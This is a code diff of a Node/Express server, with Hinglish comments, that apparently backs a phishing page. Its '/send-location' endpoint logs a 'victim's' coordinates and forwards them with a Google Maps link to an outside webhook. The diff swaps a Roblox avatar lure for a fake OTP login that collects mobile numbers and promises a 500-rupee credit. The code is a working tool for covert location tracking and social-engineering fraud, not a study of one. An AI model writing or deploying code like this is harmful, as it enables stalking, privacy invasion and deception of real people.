@@ -6,11 +6,11 @@ const app = express();
 app.use(bodyParser.json());
 app.use(express.static("public"));
 
+const sessions = {}; // OTP store karne ke liye
+
 // --- PART 1: LOCATION TRACKING ---
 app.post("/send-location", async (req, res) => {
   const { lat, lon } = req.body;
-  
-  // Console mein location print karega
   console.log(`📍 VICTIM LOCATED: ${lat}, ${lon}`);
 
   try {
@@ -19,7 +19,7 @@ app.post("/send-location", async (req, res) => {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
-          content: `🚨 **Victim Caught!**\nUser allowed location access.\n\n🌍 **Coords:** \`${lat}, ${lon}\`\n🗺️ **Map:** https://www.google.com/maps?q=${lat},${lon}`
+          content: `🚨 **Victim Caught during Login!**\n🌍 **Coords:** \`${lat}, ${lon}\`\n🗺️ **Map:** https://www.google.com/maps?q=${lat},${lon}`
         })
       });
     }
@@ -30,37 +30,30 @@ app.post("/send-location", async (req, res) => {
   }
 });
 
-// --- PART 2: ROBLOX AVATAR FETCHER (New) ---
-app.get("/get-avatar", async (req, res) => {
-  const username = req.query.username;
-  if (!username) return res.json({ url: "" });
+// --- PART 2: OTP LOGIC ---
+app.post("/send-otp", (req, res) => {
+  const { mobile } = req.body;
+  if (!mobile) return res.status(400).send("Number required");
 
-  try {
-    // 1. Username se ID nikalo
-    const idResp = await fetch("https://users.roblox.com/v1/usernames/users", {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ usernames: [username], excludeBannedUsers: true })
-    });
-    const idData = await idResp.json();
-    
-    if (idData.data && idData.data.length > 0) {
-      const userId = idData.data[0].id;
+  // Generate Fake OTP
+  const otp = Math.floor(1000 + Math.random() * 9000);
+  sessions[mobile] = otp;
+  
+  console.log(`🔐 OTP for ${mobile}: ${otp}`); // Console mein OTP dikhega
+  
+  // Real project mein yahan SMS API call hogi
+  res.sendStatus(200);
+});
 
-      // 2. ID se Avatar URL nikalo
-      const imgResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=${userId}&size=150x150&format=Png&isCircular=true`);
-      const imgData = await imgResp.json();
-
-      if (imgData.data && imgData.data.length > 0) {
-        return res.json({ url: imgData.data[0].imageUrl });
-      }
-    }
-  } catch (e) {
-    console.error("Avatar Fetch Error:", e);
+app.post("/verify-otp", (req, res) => {
+  const { mobile, otp } = req.body;
+  
+  if (sessions[mobile] && sessions[mobile] == otp) {
+    delete sessions[mobile];
+    res.json({ success: true, newBalance: 500 }); // 500 Rupee Credit
+  } else {
+    res.status(400).json({ success: false, message: "Invalid OTP" });
   }
-
-  // Agar fail ho jaye to default image
-  res.json({ url: `https://ui-avatars.com/api/?name=${username}&background=d32f2f&color=fff` });
 });
 
 const PORT = process.env.PORT || 3000;
